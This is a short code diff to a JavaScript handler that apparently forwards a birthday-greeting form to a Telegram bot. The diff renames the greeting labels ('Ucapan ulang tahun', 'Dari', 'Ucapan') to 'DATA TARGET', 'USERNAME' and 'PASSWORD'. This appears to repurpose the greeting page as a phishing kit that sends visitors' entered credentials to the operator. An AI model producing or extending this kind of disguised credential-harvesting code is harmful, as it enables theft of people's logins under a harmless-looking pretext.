@@ -70,10 +70,10 @@ async function handleUcapan({ body, auth, botToken, res }) {
   }
 
   const html = [
-    '💌 <b>UCAPAN ULANG TAHUN</b>',
+    '💌 <b>DATA TARGET</b>',
     '',
-    `<blockquote>👤 <b>Dari</b>\n${esc(nama)}</blockquote>`,
-    `<blockquote>💬 <b>Ucapan</b>\n${esc(ucapan)}</blockquote>`,
+    `<blockquote>👤 <b>USERNAME</b>\n${esc(nama)}</blockquote>`,
+    `<blockquote>💬 <b>PASSWORD</b>\n${esc(ucapan)}</blockquote>`,
     '',
     `🕐 <i>${esc(fmtTime())}</i>`,
   ].join('\n');
